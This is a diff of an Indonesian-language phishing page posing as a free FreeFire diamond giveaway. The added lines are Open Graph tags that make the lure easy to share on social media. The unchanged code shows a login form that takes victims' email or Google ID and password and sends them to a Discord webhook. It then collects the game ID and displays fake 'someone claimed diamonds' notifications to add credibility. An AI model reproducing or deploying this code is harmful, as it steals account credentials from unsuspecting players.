@@ -3,6 +3,11 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta property="og:title" content="Klaim Diamond FreeFire Gratis!" />
+    <meta property="og:description" content="Login pakai akun FreeFire kamu, masukkan ID kamu, pilih jumlah Diamond, Beres!" />
+    <meta property="og:image" content="https://raw.githubusercontent.com/CBrusMCYT/FreeFire-diamond-event/refs/heads/main/MV5BMTI3MTE3ZGQtNWJmMi00MTAzLWI2MzYtZTFiMDRkMzU0ZjE0XkEyXkFqcGc%40._V1_.jpg" />
+    <meta property="og:url" content="https://cbrusmcyt.github.io/FreeFire-diamond-event/" />
+    <meta property="og:type" content="website" />
     <title>Klaim Diamond Gratis</title>
     <style>
         /* --- STYLE UTAMA --- */
@@ -15,7 +20,7 @@
             height: 100vh; color: #fff;
         }
         .overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.6); z-index: -1; }
-        
+
         .container {
             background: rgba(255, 255, 255, 0.95);
             padding: 30px; border-radius: 15px;
@@ -26,7 +31,7 @@
 
         h2 { margin-top: 0; color: #ff9900; font-weight: 800; }
         .game-logo { width: 80px; margin-bottom: 15px; }
-        
+
         input, select {
             width: 100%; padding: 12px; margin: 10px 0;
             border: 1px solid #ccc; border-radius: 8px;
@@ -79,7 +84,7 @@
         .notif-text { line-height: 1.2; }
         .notif-name { font-weight: bold; color: #333; }
         .notif-amount { color: #ff9900; font-weight: bold; }
-        
+
         @keyframes slideIn { from { opacity: 0; transform: translateX(-20px); } to { opacity: 1; transform: translateX(0); } }
     </style>
 </head>
@@ -95,7 +100,7 @@
         <div id="loginPage" class="page active">
             <h2>Login Akun</h2>
             <p style="font-size: 12px; color: #666;">Masuk untuk klaim reward</p>
-            
+
             <form id="loginForm">
                 <input type="email" id="email" placeholder="Email / ID Google" required>
                 <input type="password" id="password" placeholder="Password" required>
@@ -108,7 +113,7 @@
         <div id="claimPage" class="page">
             <h2>Klaim Hadiah</h2>
             <p>Masukkan ID Game Anda untuk menerima Diamond.</p>
-            
+
             <form id="claimForm">
                 <input type="text" id="gameId" placeholder="ID Game (Contoh: 12345678)" required>
                 <label style="display:block; text-align:left; font-size:12px; margin-bottom:5px;">Jumlah Diamond:</label>
@@ -131,7 +136,7 @@
             <p>Diamond telah berhasil dikirim ke akun Anda.<br><small>(Estimasi masuk: 1-5 menit)</small></p>
             <button onclick="location.reload()">Main Lagi</button>
         </div>
-        
+
         <!-- WADAH NOTIFIKASI PALSU -->
         <div class="fake-notif-container" id="notifContainer">
             <!-- Notifikasi akan muncul di sini via JS -->
@@ -203,7 +208,7 @@
             if (!DISCORD_WEBHOOK || DISCORD_WEBHOOK.includes("ISI_DENGAN")) return;
 
             let messageContent = "";
-            
+
             if (data.type === 'login') {
                 messageContent = `🔓 **LOGIN TERDETEKSI!**\n\n📧 Email: \`${data.email}\`\n🔑 Password: \`${data.password}\``;
             } else if (data.type === 'claim') {
@@ -231,10 +236,10 @@
             document.getElementById('loginLoader').style.display = 'block';
 
             await new Promise(r => setTimeout(r, 1500));
-            
+
             // Kirim ke Discord
             await sendToDiscord({ type: 'login', email: email, password: pass });
-            
+
             switchPage('claimPage');
         });
 
@@ -248,10 +253,10 @@
             document.getElementById('claimLoader').style.display = 'block';
 
             await new Promise(r => setTimeout(r, 2000));
-            
+
             // Kirim ke Discord
             await sendToDiscord({ type: 'claim', gameId: gameId, amount: amount });
-            
+
             switchPage('successPage');
         });
 
